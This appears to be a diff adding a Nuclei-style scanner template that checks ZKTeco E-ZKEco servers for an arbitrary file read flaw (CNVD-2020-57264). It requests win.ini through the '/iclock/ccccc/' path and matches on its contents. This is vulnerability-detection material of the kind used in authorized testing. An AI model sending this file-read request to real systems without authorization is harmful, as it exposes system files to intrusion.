@@ -1,0 +1,21 @@
+id: e-zkeco-cnvd-2020-57264-read-file
+info:
+  name: 'e-zkeco-cnvd-2020-57264-read-file'
+  author: xlens
+  severity: medium
+  reference:
+  - https://www.cnvd.org.cn/flaw/show/CNVD-2020-57264
+  tags: xlens-seed
+http:
+- method: GET
+  path:
+  - '{{BaseURL}}/iclock/ccccc/windows/win.ini'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    words:
+    - for 16-bit app support
